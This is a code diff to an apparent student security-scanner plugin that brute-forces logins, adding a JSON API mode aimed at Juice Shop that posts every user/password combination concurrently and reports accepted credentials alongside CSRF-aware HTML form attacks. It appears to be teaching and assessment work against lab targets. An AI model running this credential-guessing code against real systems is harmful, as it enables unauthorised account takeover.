@@ -3,13 +3,16 @@ P4 - Brute force / dictionary attack on authentication.
 Category: A07:2025 Authentication Failures.
 
 Reimplemented WITHOUT hydra (ISEP brief: existing tools are forbidden).
-What is demonstrated to the jury (= the grade):
+Supports two login patterns:
+  - HTML form with optional CSRF token (DVWA pattern)
+  - REST API with JSON body (Juice Shop pattern)
+
+Key features:
   1. Automatic login-form detection (fields, action, method).
-  2. Single-use anti-CSRF token handling (DVWA / g0tmi1k pattern):
-     re-fetch a fresh page BEFORE each attempt to extract the token.
-  3. Session/cookie persistence across requests.
-  4. MULTI-SIGNAL success/failure logic (redirect + message + code + length).
-  5. Rate-limiting / lockout detection (429, artificial delays).
+  2. Single-use anti-CSRF token handling (re-fetch before each attempt).
+  3. JSON API login detection (POST JSON, success = 200, fail = 401).
+  4. Multi-signal success/failure logic (reduces false positives).
+  5. Rate-limiting / lockout detection (429).
   6. Concurrency bounded by asyncio.Semaphore (ethics by design).
 """
 from __future__ import annotations
@@ -141,6 +144,9 @@ class BruteForcePlugin(AttackPlugin):
         login_url = ctx.extra.get("login_url", target.base_url)
         users = ctx.extra.get("users", self.DEFAULT_USERS)
         passwords = ctx.extra.get("passwords", self.DEFAULT_PASSWORDS)
+        user_field = ctx.extra.get("user_field", "email")
+        pass_field = ctx.extra.get("pass_field", "password")
+        api_mode = ctx.extra.get("api_login", False)
 
         findings: list[Finding] = []
         sem = asyncio.Semaphore(ctx.max_concurrency)
@@ -153,6 +159,15 @@ class BruteForcePlugin(AttackPlugin):
                 return [self._error_finding(target, f"login unreachable: {e}")]
 
             form = detect_login_form(r.text, login_url)
+
+            if form is None and not api_mode:
+                api_mode = self._detect_api_login(login_url, r)
+
+            if api_mode:
+                return await self._run_api_bruteforce(
+                    client, sem, login_url, users, passwords,
+                    user_field, pass_field, target)
+
             if form is None:
                 return [self._error_finding(target, "no login form detected")]
 
@@ -182,6 +197,69 @@ class BruteForcePlugin(AttackPlugin):
                 title="No weak credentials found (demo dictionary)",
                 severity=Severity.INFO,
                 evidence=f"Tested {len(users)}x{len(passwords)} combinations.",
+                recommendation="Keep enforcing a strong password policy.",
+                target=login_url, plugin=self.name,
+            ))
+        return findings
+
+    @staticmethod
+    def _detect_api_login(url: str, probe_response) -> bool:
+        """Auto-detect if the endpoint is a JSON API login."""
+        ct = probe_response.headers.get("content-type", "")
+        if "json" in ct:
+            return True
+        if any(kw in url.lower() for kw in ("/rest/", "/api/", "/auth/")):
+            return True
+        return False
+
+    async def _run_api_bruteforce(
+        self, client, sem, login_url, users, passwords,
+        user_field, pass_field, target,
+    ) -> list[Finding]:
+        """Brute force a JSON API login (e.g. Juice Shop)."""
+        findings: list[Finding] = []
+        lock = asyncio.Lock()
+        found: list[tuple[str, str, int, str]] = []
+
+        async def attempt(u: str, p: str) -> None:
+            payload = {user_field: u, pass_field: p}
+            async with sem:
+                try:
+                    r = await client.post(login_url, json=payload)
+                except httpx.HTTPError:
+                    return
+            if r.status_code == 429:
+                return
+            if r.status_code == 200:
+                async with lock:
+                    found.append((u, p, r.status_code, r.text[:200]))
+
+        await asyncio.gather(*(attempt(u, p) for u in users for p in passwords))
+
+        for u, p, status, body in found:
+            has_token = "token" in body.lower()
+            findings.append(Finding(
+                category="A07:2025 Authentication Failures",
+                title=f"Valid weak credentials: {u}:{p}",
+                severity=Severity.HIGH,
+                cvss_vector="CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N",
+                cvss_score=8.7,
+                evidence=(f"JSON API login accepted {u}:{p}.\n"
+                          f"Status: {status}. "
+                          f"Auth token returned: {'yes' if has_token else 'no'}."),
+                recommendation=("Enforce a strong password policy, account lockout "
+                                "after N failures, rate-limiting and MFA."),
+                target=login_url, plugin=self.name,
+                request=f"POST {login_url} JSON {{{user_field}: ..., {pass_field}: ...}}",
+                response=f"HTTP {status}",
+            ))
+
+        if not findings:
+            findings.append(Finding(
+                category="A07:2025 Authentication Failures",
+                title="No weak credentials found (demo dictionary)",
+                severity=Severity.INFO,
+                evidence=f"JSON API mode. Tested {len(users)}x{len(passwords)} combinations.",
                 recommendation="Keep enforcing a strong password policy.",
                 target=login_url, plugin=self.name,
             ))
